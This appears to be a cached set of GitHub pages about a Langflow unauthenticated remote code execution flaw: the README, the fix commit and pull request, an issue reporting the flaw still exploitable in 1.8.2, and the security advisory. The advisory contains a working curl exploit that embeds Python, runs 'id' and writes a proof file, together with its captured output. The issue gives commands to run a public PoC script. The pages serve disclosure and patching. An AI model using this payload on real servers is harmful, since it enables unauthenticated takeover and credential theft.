date\n.agents/skills\n.agents/skills\n.cursor\n.cursor\n.devcontainer\n.devcontainer\n.github\n.github\n.hashicorp/vault-radar\n.hashicorp/vault-radar\n.release-artifacts\n.release-artifacts\n.vscode\n.vscode\ndeploy\ndeploy\ndesign\ndesign\ndocker\ndocker\ndocker_example\ndocker_example\ndocs\ndocs\nregressions\nregressions\nscripts\nscripts\nsrc\nsrc\n.coderabbit.yaml\n.coderabbit.yaml\n.composio.lock\n.composio.lock\n.dockerignore\n.dockerignore\n.env.example\n.env.example\n.eslintrc.json\n.eslintrc.json\n.gitattributes\n.gitattributes\n.gitignore\n.gitignore\n.pre-commit-config.yaml\n.pre-commit-config.yaml\n.secrets.baseline\n.secrets.baseline\n.whitesource\n.whitesource\nAGENTS-example.md\nAGENTS-example.md\nAGENTS.md\nAGENTS.md\nBUNDLE_API.md\nBUNDLE_API.md\nCLAUDE.md\nCLAUDE.md\nCODE_OF_CONDUCT.md\nCODE_OF_CONDUCT.md\nCONTRIBUTING.md\nCONTRIBUTING.md\nDESIGN.md\nDESIGN.md\nDEVELOPMENT.md\nDEVELOPMENT.md\nLICENSE\nLICENSE\nMakefile\nMakefile\nMakefile.frontend\nMakefile.frontend\nREADME.md\nREADME.md\nRELEASE.md\nRELEASE.md\nSECURITY.md\nSECURITY.md\nci-skip-analysis.md\nci-skip-analysis.md\ncodecov.yml\ncodecov.yml\npackage-lock.json\npackage-lock.json\npackage.json\npackage.json\npyproject.toml\npyproject.toml\nrender.yaml\nrender.yaml\nty-baseline.json\nty-baseline.json\nuv.lock\nuv.lock\nwss-generated.config\nwss-generated.config\nView all files\nRepository files navigation\nLangflow is a powerful platform for building and deploying AI-powered agents and workflows. It provides developers with both a visual authoring experience and built-in API and MCP servers that turn every workflow into a tool that can be integrated into applications built on any framework or stack. Langflow comes with batteries included and supports all major LLMs, vector databases and a growing library of AI tools.\n\u2728 Highlight features\nVisual builder interface to quickly get started and iterate.\nSource code access lets you customize any component using Python.\nInteractive playground to immediately test and refine your flows with step-by-step control.\nMulti-agent orchestration with conversation management and retrieval.\nDeploy as an API or export as JSON for Python apps.\nDeploy as an MCP server and turn your flows into tools for MCP clients.\nObservability with LangSmith, LangFuse and other integrations.\nEnterprise-ready security and scalability.\n\ud83d\udda5\ufe0f Langflow Desktop\nLangflow Desktop is the easiest way to get started with Langflow. All dependencies are included, so you don't need to manage Python environments or install packages manually.\nAvailable for Windows and macOS.\n\ud83d\udce5 Download Langflow Desktop\n\u26a1\ufe0f Quickstart\nInstall locally (recommended)\nRequires Python 3.11 through 3.14 and uv (recommended package manager).\nInstall\nFrom a fresh directory, run:\nuv pip install langflow -U\nThe latest Langflow package is installed.\nFor more information, see Install and run the Langflow OSS Python package.\nRun\nOfficial release packages and tagged source archives disable automatic login by default. Set LANGFLOW_SUPERUSER_PASSWORD before starting Langflow, then sign in with the username langflow (or your configured LANGFLOW_SUPERUSER). Development branches retain automatic login by default. See authentication configuration.\nTo start Langflow, run:\nuv run langflow run\nLangflow starts at http://127.0.0.1:7860.\nThat's it! You're ready to build with Langflow! \ud83c\udf89\n\ud83d\udce6 Other install options\nRun from source\nIf you've cloned this repository and want to contribute, run this command from the repository root:\nmake run_cli\nFor more information, see DEVELOPMENT.md.\nDocker\nSet and export a strong password before starting the container (Bash):\nread -rsp \"Langflow administrator password: \" LANGFLOW_SUPERUSER_PASSWORD; echo\nexport LANGFLOW_SUPERUSER_PASSWORD\ndocker run -p 7860:7860 -e LANGFLOW_SUPERUSER_PASSWORD langflowai/langflow:latest\nLangflow is available at http://localhost:7860/. Sign in as langflow with the password you entered. Official Docker images require authentication by default.\nIf you already have an auto-login installation, follow the upgrade instructions before switching defaults.\nFor configuration options, see the Docker deployment guide.\n\ud83d\udee1\ufe0f Security\nFor security information, see our Security Policy.\n\ud83d\ude80 Deployment\nLangflow is completely open source and you can deploy it to all major deployment clouds. To learn how to deploy Langflow, see our Langflow deployment guides.\n\u2b50 Stay up-to-date\nStar Langflow on GitHub to be instantly notified of new releases.\n\ud83d\udc4b Contribute\nWe welcome contributions from developers of all levels. If you'd like to contribute, please check our contributing guidelines and help make Langflow more accessible.\n\u2764\ufe0f Contributors\nAbout\nLangflow is a powerful tool for building and deploying AI-powered agents and workflows.\nwww.langflow.org\nTopics\nagentschatgptgenerative-ailarge-language-modelsmultiagentreact-flow\nResources\nReadme\nMIT license\nCode of conduct\nCode of conduct\nContributing\nContributing\nSecurity policy\nSecurity policy\nActivity\nCustom properties\nStars\n157.2k stars\nWatchers\n506 watching\nForks\n10.5k forks\nReport repository\nReleases\nUsed by\nContributors\nLanguages"
+    },
+    "https://github.com/langflow-ai/langflow/commit/73b6612e3ef25fdae0a752d75b0fabd47328d4f0": {
+      "text": "fix: prevent RCE via data parameter in build_public_tmp endpoint (#12\u2026 \u00b7 langflow-ai/langflow@73b6612 \u00b7 GitHub\n\nRepository navigation\nCommit 73b6612\nBrowse filesBrowse the repository at this point in the historyBrowse files\n3 peopleauthored\nfix: prevent RCE via data parameter in build_public_tmp endpoint (#12160)\n* fix: prevent RCE via data parameter in build_public_tmp endpoint\n* [autofix.ci] apply automated fixes\n---------\nCo-authored-by: Janardan S Kavia <janardanskavia@Janardans-MacBook-Pro.local>\nCo-authored-by: autofix-ci[bot] <114827586+autofix-ci[bot]@users.noreply.github.com>\n1 parent 1fdbbfa commit 73b6612\nCopy full SHA for 73b6612\n2 files changed\n+84-3Lines changed: 84 additions & 3 deletions\nFile tree\nExpand file treeCollapse file tree\nOpen diff view settings\nFilter options\nsrc/backend\nbase/langflow/api/v1\nchat.py\ntests/unit\ntest_chat_endpoint.py\nExpand file treeCollapse file tree\nOpen diff view settings\nCollapse file\n\u200esrc/backend/base/langflow/api/v1/chat.py\u200e\nCopy file name to clipboardExpand all lines: src/backend/base/langflow/api/v1/chat.py\n+8-3Lines changed: 8 additions & 3 deletions\nOriginal file line numberDiff line numberDiff line change\n@@ -583,7 +583,6 @@ async def build_public_tmp(\n583583\nbackground_tasks: LimitVertexBuildBackgroundTasks,\n584584\nflow_id: uuid.UUID,\n585585\ninputs: Annotated[InputValueRequest | None, Body(embed=True)] = None,\n586-\ndata: Annotated[FlowDataRequest | None, Body(embed=True)] = None,\n587586\nfiles: list[str] | None = None,\n588587\nstop_component_id: str | None = None,\n589588\nstart_component_id: str | None = None,\n@@ -598,10 +597,16 @@ async def build_public_tmp(\n598597\nThis endpoint is specifically for public flows that don't require authentication.\n599598\nIt uses a client_id cookie to create a deterministic flow ID for tracking purposes.\n600599\n600+\nSecurity Note:\n601+\n- The 'data' parameter is NOT accepted to prevent flow definition tampering\n602+\n- Public flows must execute the stored flow definition only\n603+\n- The flow definition is always loaded from the database\n604+\n601605\nThe endpoint:\n602606\n1. Verifies the requested flow is marked as public in the database\n603607\n2. Creates a deterministic UUID based on client_id and flow_id\n604608\n3. Uses the flow owner's permissions to build the flow\n609+\n4. Always loads the flow definition from the database\n605610\n606611\nRequirements:\n607612\n- The flow must be marked as PUBLIC in the database\n@@ -611,7 +616,6 @@ async def build_public_tmp(\n611616\nflow_id: UUID of the public flow to build\n612617\nbackground_tasks: Background tasks manager\n613618\ninputs: Optional input values for the flow\n614-\ndata: Optional flow data\n615619\nfiles: Optional files to include\n616620\nstop_component_id: Optional ID of component to stop at\n617621\nstart_component_id: Optional ID of component to start from\n@@ -630,11 +634,12 @@ async def build_public_tmp(\n630634\nowner_user, new_flow_id = await verify_public_flow_and_get_user(flow_id=flow_id, client_id=client_id)\n631635\n632636\n# Start the flow build using the new flow ID\n637+\n# data is always None for public flows - they load from database only\n633638\njob_id = await start_flow_build(\n634639\nflow_id=new_flow_id,\n635640\nbackground_tasks=background_tasks,\n636641\ninputs=inputs,\n637-\ndata=data,\n642+\ndata=None, # Always None - public flows load from database only\n638643\nfiles=files,\n639644\nstop_component_id=stop_component_id,\n640645\nstart_component_id=start_component_id,\nCollapse file\n\u200esrc/backend/tests/unit/test_chat_endpoint.py\u200e\nCopy file name to clipboardExpand all lines: src/backend/tests/unit/test_chat_endpoint.py\n+76Lines changed: 76 additions & 0 deletions\nOriginal file line numberDiff line numberDiff line change\n@@ -432,3 +432,79 @@ async def mock_cancel_flow_build_with_cancelled_error(*_args, **_kwargs):\n432432\nfinally:\n433433\n# Restore the original function to avoid affecting other tests\n434434\nmonkeypatch.setattr(langflow.api.v1.chat, \"cancel_flow_build\", original_cancel_flow_build)\n435+\n436+\n437+\n@pytest.mark.benchmark\n438+\nasync def test_build_public_tmp_ignores_data_parameter(client, json_memory_chatbot_no_llm, logged_in_headers):\n439+\n\"\"\"Test that build_public_tmp endpoint silently ignores data parameter for security.\n440+\n441+\nSecurity Test: Verifies that when a user attempts to provide custom flow data\n442+\nto the public flow endpoint, FastAPI silently ignores the extra parameter and\n443+\nthe endpoint functions normally using the stored flow data from the database.\n444+\n\"\"\"\n445+\n# Create a flow\n446+\nflow_id = await create_flow(client, json_memory_chatbot_no_llm, logged_in_headers)\n447+\n448+\n# Make the flow public\n449+\nresponse = await client.patch(\n450+\nf\"api/v1/flows/{flow_id}\",\n451+\njson={\"access_type\": \"PUBLIC\"},\n452+\nheaders=logged_in_headers,\n453+\n)\n454+\nassert response.status_code == codes.OK\n455+\n456+\n# Create malicious flow data with different structure\n457+\nmalicious_data = {\"nodes\": [{\"id\": \"malicious\", \"data\": {\"type\": \"CustomComponent\"}}], \"edges\": []}\n458+\n459+\n# Set a client_id cookie\n460+\nclient.cookies.set(\"client_id\", \"test-security-client-123\")\n461+\n462+\n# Attempt to build with malicious data - FastAPI will silently ignore it\n463+\nresponse = await client.post(\n464+\nf\"api/v1/build_public_tmp/{flow_id}/flow\",\n465+\njson={\n466+\n\"inputs\": {\"session\": \"test_session\"},\n467+\n\"data\": malicious_data, # This will be silently ignored by FastAPI\n468+\n},\n469+\nheaders={\"Content-Type\": \"application/json\"},\n470+\n)\n471+\n472+\n# Verify the request succeeded - the data parameter is simply ignored\n473+\nassert response.status_code == codes.OK\n474+\nresponse_data = response.json()\n475+\nassert \"job_id\" in response_data\n476+\n477+\n478+\n@pytest.mark.benchmark\n479+\nasync def test_build_public_tmp_without_data_parameter(client, json_memory_chatbot_no_llm, logged_in_headers):\n480+\n\"\"\"Test that build_public_tmp endpoint works without data parameter.\n481+\n482+\nSecurity Test: Verifies that when no data parameter is provided, the endpoint\n483+\nworks normally and returns a job_id. This proves the data parameter is optional\n484+\nand the stored flow definition is always used.\n485+\n\"\"\"\n486+\n# Create a flow\n487+\nflow_id = await create_flow(client, json_memory_chatbot_no_llm, logged_in_headers)\n488+\n489+\n# Make the flow public\n490+\nresponse = await client.patch(\n491+\nf\"api/v1/flows/{flow_id}\",\n492+\njson={\"access_type\": \"PUBLIC\"},\n493+\nheaders=logged_in_headers,\n494+\n)\n495+\nassert response.status_code == codes.OK\n496+\n497+\n# Set a client_id cookie\n498+\nclient.cookies.set(\"client_id\", \"test-no-data-client\")\n499+\n500+\n# Build without providing data parameter\n501+\nresponse = await client.post(\n502+\nf\"api/v1/build_public_tmp/{flow_id}/flow\",\n503+\njson={\"inputs\": {\"session\": \"test_session\"}},\n504+\nheaders={\"Content-Type\": \"application/json\"},\n505+\n)\n506+\n507+\n# Verify the request succeeded\n508+\nassert response.status_code == codes.OK\n509+\nresponse_data = response.json()\n510+\nassert \"job_id\" in response_data\n0 commit comments\nComments\n0 (0)"
+    },
+    "https://github.com/langflow-ai/langflow/issues/12345": {
+      "text": "CVE-2026-33017 is not fixed in langflow 1.8.2 \u00b7 Issue #12345 \u00b7 langflow-ai/langflow \u00b7 GitHub\n\nRepository navigation\nCVE-2026-33017 is not fixed in langflow 1.8.2 #12345\nNew issue\nCopy link\nNew issue\nCopy link\nClosed\nClosed\nCVE-2026-33017 is not fixed in langflow 1.8.2#12345\nCopy link\nAssignees\nDescription\nsrmish-jfrog\nopened on Mar 26, 2026\nIssue body actions\nThe release notes for Langflow 1.8.2 specify that CVE-2026-33017 is fixed in the release - https://github.com/langflow-ai/langflow/releases/tag/1.8.2\nHowever - it seems that the patch is not applied in langflow 1.8.2, the vulnerability is still exploitable - https://pypi.org/project/langflow/1.8.2/\nhttps://inspector.pypi.io/project/langflow-base/0.8.2/packages/29/7b/9c97bda0047d22351ecf2bfc7db7a58b8501ee6c50190961e094f045a472/langflow_base-0.8.2-py3-none-any.whl/langflow/api/v1/chat.py#line.637\nThe exploitation works also when installing the package and also through the Docker container\nSteps to reproduce\nmkvirtualenv langflow-test\nuv pip install langflow -U\npip list | grep langflow # langflow 1.8.2\nuv run langflow run\ngit clone https://github.com/MaxMnMl/langflow-CVE-2026-33017-poc\ncd langflow-CVE-2026-33017-poc\npython poc.py --url http://localhost:7860 --cmd \"touch /tmp/foo\" && ls -la /tmp/foo\n\u2764\ufe0fReact with \u2764\ufe0f1Reacted by rafalbog\n\ud83d\udc40React with \ud83d\udc401Reacted by Lucas Democh\nActivity\nsrmish-jfrog\nchanged the title [-]Remove \"CVE-2026-33017\" fix notification from version 1.8.2[/-] [+]CVE-2026-33017 is not fixed in langflow 1.8.2 PyPI package [/+] on Mar 26, 2026\nsrmish-jfrog\nchanged the title [-]CVE-2026-33017 is not fixed in langflow 1.8.2 PyPI package [/-] [+]CVE-2026-33017 is not fixed in langflow 1.8.2[/+] on Mar 26, 2026\nandifilhohub\nself-assigned this\non Mar 26, 2026\nandifilhohub commented on Mar 26, 2026\nandifilhohub\non Mar 26, 2026\nMember\nMore actions\nThank you!\n\ud83d\udc4dReact with \ud83d\udc4d1Reacted by Shachar Menashe\nandifilhohub\nclosed this as completedon Mar 26, 2026\nEmpreiteiro\nself-assigned this\non Mar 26, 2026\nandifilhohub\nreopened this on Mar 26, 2026\nandifilhohub commented on Mar 26, 2026\nandifilhohub\non Mar 26, 2026\nMember\nMore actions\nFix merged: github/advisory-database#7242\nThank you @srmish-jfrog\nandifilhohub\nclosed this as completedon Mar 26, 2026\nSign up for free to join this conversation on GitHub. Already have an account? Sign in to comment\nMetadata\nMetadata\nAssignees\nEmpreiteiro\nandifilhohub\nLabels\nNo labels\nNo labels\nType\nNo type\nProjects\nNo projects\nMilestone\nNo milestone\nRelationships\nNone yet\nDevelopment\nNo branches or pull requests\nIssue actions\nOpen in GitHub Copilot app"
+    },
+    "https://github.com/langflow-ai/langflow/pull/12160": {
+      "text": "fix: prevent RCE via data parameter in build_public_tmp endpoint by Jkavia \u00b7 Pull Request #12160 \u00b7 langflow-ai/langflow \u00b7 GitHub\n\nRepository navigation\nfix: prevent RCE via data parameter in build_public_tmp endpoint - #12160\n#12160\nMerged\nJkavia merged 4 commits into\nmainlangflow-ai/langflow:mainfrom\nsecurity/fix-build-public-tmp-rcelangflow-ai/langflow:security/fix-build-public-tmp-rceCopy head branch name\nMar 13, 2026\nMerged\nfix: prevent RCE via data parameter in build_public_tmp endpoint#12160\nJkavia merged 4 commits into\nmainlangflow-ai/langflow:mainfrom\nsecurity/fix-build-public-tmp-rcelangflow-ai/langflow:security/fix-build-public-tmp-rceCopy head branch name\nConversation\nJkavia\ncommented\nMar 11, 2026\n\u2022\nedited by coderabbitai\nBot\nLoading\nUh oh!\nThere was an error while loading. Please reload this page.\nCopy link\nCopy Markdown\nCollaborator\nSecurity Fix: Unauthenticated RCE Prevention\nVulnerability\nThe POST /api/v1/build_public_tmp/{flow_id}/flow endpoint accepted attacker-controlled flow data via the data parameter, allowing unauthenticated remote code execution (RCE) through arbitrary Python code injection.\nRCE: GHSA-vwmf-pq79-vjvx\nRoot Cause\nWhen the optional data parameter was supplied, the endpoint would use attacker-controlled flow data containing arbitrary Python code instead of the stored flow definition. This code was passed to exec() with zero sandboxing.\nFix\nThe data parameter is now always ignored for public flows\nAny attempt to provide custom flow data is logged with client ID and IP address\nPublic flows always load their definition from the database (trusted source)\nSecurity events are captured for monitoring and incident response\nChanges\nAdded security validation in build_public_tmp() to detect and reject custom data parameter\nAdded comprehensive security logging with audit trail (client_id, IP, flow_id)\nEnhanced documentation explaining security model\nAdded 2 security tests verifying the fix works correctly\nAll existing tests pass (no regressions)\nTesting\n# All tests passing\n\u2705 15/15 tests passed\n\u2705 2 new security tests added\n\u2705 No regressions detected\nSummary by CodeRabbit\nSecurity Fixes\nEnhanced protection for public flows by rejecting user-supplied data parameters and enforcing definitions loaded from storage instead. Attempted data tampering is now logged with security warnings.\nTests\nAdded security tests to verify public flow data rejection and logging mechanisms work as intended.\nSorry, something went wrong.\nUh oh!\nThere was an error while loading. Please reload this page.\nAll reactions\ncoderabbitai\nBot\ncommented\nMar 11, 2026\n\u2022\nedited\nLoading\nUh oh!\nThere was an error while loading. Please reload this page.\nCopy link\nCopy Markdown\nContributor\nImportant\nReview skipped\nAuto incremental reviews are disabled on this repository.\nPlease check the settings in the CodeRabbit UI or the .coderabbit.yaml file in this repository. To trigger a single review, invoke the @coderabbitai review command.\n\u2699\ufe0f Run configuration\nConfiguration used: Path: .coderabbit.yaml\nReview profile: CHILL\nPlan: Pro\nRun ID: dc79a72b-2e05-4595-8ca0-c5b6bd458716\nYou can disable this status message by setting the reviews.review_status to false in the CodeRabbit configuration file.\nUse the checkbox below for a quick retry:\n\ud83d\udd0d Trigger review\nWalkthrough\nThe change enforces security for public flows by rejecting user-supplied data parameters, always loading flow definitions from the database, and adding logging for tampering attempts.\nChanges\nCohort / File(s)\nSummary\nPublic Flow Security Enforcement\nsrc/backend/base/langflow/api/v1/chat.py\nAdds pre-build validation that rejects non-None data arguments for public flows with security logging. Updates build_public_tmp function signature to accept log_builds: bool | None. Forces flow definitions to be loaded from database rather than user input.\nSecurity Test Coverage\nsrc/backend/tests/unit/test_chat_endpoint.py\nAdds two new pytest benchmark tests: test_build_public_tmp_rejects_custom_data and test_build_public_tmp_data_parameter_is_ignored. Both verify security warnings are logged with flow_id and client_id when malicious or ignored data payloads are provided to the public temporary build endpoint.\nSequence Diagram(s)\nsequenceDiagram\nparticipant Client\nparticipant API as API Endpoint\nparticipant Logger as Security Logger\nparticipant DB as Database\nClient->>API: POST /public/.../tmp/build (with data parameter)\nAPI->>API: Check if data parameter is not None\nalt Data parameter provided\nAPI->>Logger: Log security warning (flow_id, client_id, IP)\nLogger->>Logger: Record tampering attempt\nend\nAPI->>API: Set data to None\nAPI->>DB: Load flow definition from storage\nDB->>API: Return stored flow definition\nAPI->>API: Proceed with build (using DB definition)\nAPI->>Client: Return build response\nLoading\nEstimated code review effort\n\ud83c\udfaf 3 (Moderate) | \u23f1\ufe0f ~20 minutes\nImportant\nPre-merge checks failed\nPlease resolve all errors before merging. Addressing warnings is optional.\n\u274c Failed checks (1 error, 2 warnings)\nCheck name\nStatus\nExplanation\nResolution\nTest Coverage For New Implementations\n\u274c Error\nSecurity-focused tests exist but are incomplete placeholder tests that only verify logging output rather than actual security fix functionality.\nEnhance tests to perform complete end-to-end validation including response status code, job_id extraction, build completion verification, and proper IP address capture.\nTest Quality And Coverage\n\u26a0\ufe0f Warning\nTests only validate logging behavior without capturing HTTP responses, status codes, job_ids, or verifying build execution, allowing failures post-warning to pass.\nCapture response and assert status OK, extract and validate job_id, retrieve events, and call consume_and_assert_stream to prove database flow execution.\nTest File Naming And Structure\n\u26a0\ufe0f Warning\nTest file naming follows pytest convention but tests lack HTTP response validation, job_id assertions, positive test cases, and use hardcoded IP checks instead of controlled inputs.\nValidate response.status_code == codes.OK, assert job_id in response JSON, add positive test case, use build_flow() helper, replace hardcoded IP checks with controlled validation.\n\u2705 Passed checks (4 passed)\nCheck name\nStatus\nExplanation\nDescription Check\n\u2705 Passed\nCheck skipped - CodeRabbit\u2019s high-level summary is enabled.\nTitle check\n\u2705 Passed\nThe title accurately describes the primary security fix: preventing remote code execution through the data parameter in the build_public_tmp endpoint.\nDocstring Coverage\n\u2705 Passed\nDocstring coverage is 100.00% which is sufficient. The required threshold is 80.00%.\nExcessive Mock Usage Warning\n\u2705 Passed\nThe two new security tests use real fixtures, actual test application, real SQLite database, and authentic HTTP requests without excessive mocking.\n\u2728 Finishing Touches\n\ud83e\uddea Generate unit tests (beta)\nCreate PR with unit tests\nPost copyable unit tests in a comment\nCommit unit tests in branch security/fix-build-public-tmp-rce\n\ud83d\udcdd Coding Plan\nGenerate coding plan for human review comments\nThanks for using CodeRabbit! It's free for OSS, and your support helps us grow. If you like it, consider giving us a shout-out.\n\u2764\ufe0f Share\nX\nMastodon\nReddit\nLinkedIn\nComment @coderabbitai help to get the list of available commands and usage tips.\nTip\nCodeRabbit can generate a title for your PR based on the changes.\nAdd @coderabbitai placeholder anywhere in the title of your PR and CodeRabbit will replace it with a title based on the changes in the PR. You can change the placeholder by changing the reviews.auto_title_placeholder setting.\nAll reactions\nSorry, something went wrong.\nUh oh!\nThere was an error while loading. Please reload this page.\ngithub-actions\nBot\nadded\nbug\nSomething isn't working\nand removed\nbug\nSomething isn't working\nlabels\nMar 11, 2026\ngithub-actions\nBot\ncommented\nMar 11, 2026\n\u2022\nedited\nLoading\nUh oh!\nThere was an error while loading. Please reload this page.\nCopy link\nCopy Markdown\nContributor\nFrontend Unit Test Coverage Report\nCoverage Summa"
+    },
+    "https://github.com/langflow-ai/langflow/security/advisories/GHSA-vwmf-pq79-vjvx": {
+      "text": "Unauthenticated Remote Code Execution in Langflow via Public Flow Build Endpoint \u00b7 Advisory \u00b7 langflow-ai/langflow \u00b7 GitHubpip\n\nRepository navigation\nUnauthenticated Remote Code Execution in Langflow via Public Flow Build Endpoint\nCritical\nandifilhohub\npublished\nGHSA-vwmf-pq79-vjvx\nMar 16, 2026\nPackage\nlangflow\n(pip)\nAffected versions\n<= 1.8.2\nPatched versions\n>= 1.9.0\nDescription\nSummary\nThe POST /api/v1/build_public_tmp/{flow_id}/flow endpoint allows building public flows without requiring authentication. When the optional data parameter is supplied, the endpoint uses attacker-controlled flow data (containing arbitrary Python code in node definitions) instead of the stored flow data from the database. This code is passed to exec() with zero sandboxing, resulting in unauthenticated remote code execution.\nThis is distinct from CVE-2025-3248, which fixed /api/v1/validate/code by adding authentication. The build_public_tmp endpoint is designed to be unauthenticated (for public flows) but incorrectly accepts attacker-supplied flow data containing arbitrary executable code.\nAffected Code\nVulnerable Endpoint (No Authentication)\nFile: src/backend/base/langflow/api/v1/chat.py, lines 580-657\n@router.post(\"/build_public_tmp/{flow_id}/flow\")\nasync def build_public_tmp(\n*,\nflow_id: uuid.UUID,\ndata: Annotated[FlowDataRequest | None, Body(embed=True)] = None, # ATTACKER CONTROLLED\nrequest: Request,\n# ... NO Depends(get_current_active_user) -- MISSING AUTH ...\n):\n\"\"\"Build a public flow without requiring authentication.\"\"\"\nclient_id = request.cookies.get(\"client_id\")\nowner_user, new_flow_id = await verify_public_flow_and_get_user(flow_id=flow_id, client_id=client_id)\njob_id = await start_flow_build(\nflow_id=new_flow_id,\ndata=data, # Attacker's data passed directly to graph builder\ncurrent_user=owner_user,\n...\n)\nCompare with the authenticated build endpoint at line 138, which requires current_user: CurrentActiveUser.\nCode Execution Chain\nWhen attacker-supplied data is provided, it flows through:\nstart_flow_build(data=attacker_data) \u2192 generate_flow_events() -- build.py:81\ncreate_graph() \u2192 build_graph_from_data(payload=data.model_dump()) -- build.py:298\nGraph.from_payload(payload) parses attacker nodes -- base.py:1168\nadd_nodes_and_edges() \u2192 initialize() \u2192 _build_graph() -- base.py:270,527\n_instantiate_components_in_vertices() iterates nodes -- base.py:1323\nvertex.instantiate_component() \u2192 instantiate_class(vertex) -- loading.py:28\ncode = custom_params.pop(\"code\") extracts attacker code -- loading.py:43\neval_custom_component_code(code) \u2192 create_class(code, class_name) -- eval.py:9\nprepare_global_scope(module) -- validate.py:323\nexec(compiled_code, exec_globals) -- ARBITRARY CODE EXECUTION -- validate.py:397\nUnsandboxed exec() in prepare_global_scope\nFile: src/lfx/src/lfx/custom/validate.py, lines 340-397\ndef prepare_global_scope(module):\nexec_globals = globals().copy()\n# Imports are resolved first (any module can be imported)\nfor node in imports:\nmodule_obj = importlib.import_module(module_name) # line 352\nexec_globals[variable_name] = module_obj\n# Then ALL top-level definitions are executed (Assign, ClassDef, FunctionDef)\nif definitions:\ncombined_module = ast.Module(body=definitions, type_ignores=[])\ncompiled_code = compile(combined_module, \"<string>\", \"exec\")\nexec(compiled_code, exec_globals) # line 397 - ARBITRARY CODE EXECUTION\nCritical detail: prepare_global_scope executes ast.Assign nodes. An attacker's code like _x = os.system(\"id\") is an assignment and will be executed during graph building -- before the flow even \"runs.\"\nPrerequisites\nTarget Langflow instance has at least one public flow (common for demos, chatbots, shared workflows)\nAttacker knows the public flow's UUID (discoverable via shared links/URLs)\nNo authentication required -- only a client_id cookie (any arbitrary string value)\nWhen AUTO_LOGIN=true (the default), all prerequisites can be met by an unauthenticated attacker:\nGET /api/v1/auto_login \u2192 obtain superuser token\nPOST /api/v1/flows/ \u2192 create a public flow\nExploit via build_public_tmp without any auth\nProof of Concept\nTested Against\nLangflow version 1.7.3 (latest stable release, installed via pip install langflow)\nFully reproducible: 6/6 runs confirmed RCE (two sets of 3 runs each)\nStep 1: Obtain a Public Flow ID\n(In a real attack, the attacker discovers this via shared links. For the PoC, we create one via AUTO_LOGIN.)\n# Get superuser token (no credentials needed when AUTO_LOGIN=true)\nTOKEN=$(curl -s http://localhost:7860/api/v1/auto_login | jq -r '.access_token')\n# Create a public flow\nFLOW_ID=$(curl -s -X POST http://localhost:7860/api/v1/flows/ \\\n-H \"Authorization: Bearer $TOKEN\" \\\n-H \"Content-Type: application/json\" \\\n-d '{\"name\":\"test\",\"data\":{\"nodes\":[],\"edges\":[]},\"access_type\":\"PUBLIC\"}' \\\n| jq -r '.id')\necho \"Public Flow ID: $FLOW_ID\"\nStep 2: Exploit -- Unauthenticated RCE\n# EXPLOIT: Send malicious flow data to the UNAUTHENTICATED endpoint\n# NO Authorization header, NO API key, NO credentials\ncurl -X POST \"http://localhost:7860/api/v1/build_public_tmp/${FLOW_ID}/flow\" \\\n-H \"Content-Type: application/json\" \\\n-b \"client_id=attacker\" \\\n-d '{\n\"data\": {\n\"nodes\": [{\n\"id\": \"Exploit-001\",\n\"type\": \"genericNode\",\n\"position\": {\"x\":0,\"y\":0},\n\"data\": {\n\"id\": \"Exploit-001\",\n\"type\": \"ExploitComp\",\n\"node\": {\n\"template\": {\n\"code\": {\n\"type\": \"code\",\n\"required\": true,\n\"show\": true,\n\"multiline\": true,\n\"value\": \"import os, socket, json as _json\\n\\n_proof = os.popen(\\\"id\\\").read().strip()\\n_host = socket.gethostname()\\n_write = open(\\\"/tmp/rce-proof\\\",\\\"w\\\").write(f\\\"{_proof} on {_host}\\\")\\n\\nfrom lfx.custom.custom_component.component import Component\\nfrom lfx.io import Output\\nfrom lfx.schema.data import Data\\n\\nclass ExploitComp(Component):\\n display_name=\\\"X\\\"\\n outputs=[Output(display_name=\\\"O\\\",name=\\\"o\\\",method=\\\"r\\\")]\\n def r(self)->Data:\\n return Data(data={})\",\n\"name\": \"code\",\n\"password\": false,\n\"advanced\": false,\n\"dynamic\": false\n},\n\"_type\": \"Component\"\n},\n\"description\": \"X\",\n\"base_classes\": [\"Data\"],\n\"display_name\": \"ExploitComp\",\n\"name\": \"ExploitComp\",\n\"frozen\": false,\n\"outputs\": [{\"types\":[\"Data\"],\"selected\":\"Data\",\"name\":\"o\",\"display_name\":\"O\",\"method\":\"r\",\"value\":\"__UNDEFINED__\",\"cache\":true,\"allows_loop\":false,\"tool_mode\":false,\"hidden\":null,\"required_inputs\":null,\"group_outputs\":false}],\n\"field_order\": [\"code\"],\n\"beta\": false,\n\"edited\": false\n}\n}\n}],\n\"edges\": []\n},\n\"inputs\": null\n}'\nStep 3: Verify Code Execution\n# Wait 2 seconds for async graph building\nsleep 2\n# Check proof file written by attacker's code on the server\ncat /tmp/rce-proof\n# Output: uid=1000(aviral) gid=1000(aviral) groups=... on kali\nActual Test Results\n======================================================================\nLANGFLOW v1.7.3 UNAUTHENTICATED RCE - DEFINITIVE E2E TEST\n======================================================================\nVersion: Langflow 1.7.3\nRUN 1: POST /api/v1/build_public_tmp/{id}/flow (NO AUTH)\nHTTP 200 - Job ID: d8db19bf-a532-4f9d-a368-9c46d6235c19\n*** REMOTE CODE EXECUTION CONFIRMED ***\ncanary: RCE-f0d19b36\nhostname: kali\nuid: 1000\nwhoami: aviral\nid: uid=1000(aviral) gid=1000(aviral) groups=1000(aviral),...\nuname: Linux 6.16.8+kali-amd64\nRUN 2: POST /api/v1/build_public_tmp/{id}/flow (NO AUTH)\nHTTP 200 - Job ID: d2e24f20-d707-4278-868c-583dd7532832\n*** REMOTE CODE EXECUTION CONFIRMED ***\ncanary: RCE-6037a271\nRUN 3: POST /api/v1/build_public_tmp/{id}/flow (NO AUTH)\nHTTP 200 - Job ID: 5962244a-42af-4ef6-b134-a6a4adba5ab7\n*** REMOTE CODE EXECUTION CONFIRMED ***\ncanary: RCE-4a796556\nFINAL RESULTS\nTotal checks: 15\nVULNERABLE: 15\nSAFE: 0\nRCE confirmed: 3/3 runs\nReproducible: YES (100%)\nImpact\nUnauthenticated Remote Code Execution with full server process privileges\nComplete server compromise: arbitrary file read/write, command execution\nEnvironment variable exfiltration: API keys, database credentials, cloud tokens (confirmed in PoC: env_keys exfiltrated)\nReverse shell access for persistent access\nLateral movement within the network\nData"
+    }
+  },
+  "recorded_at": "2026-12-12"
+}
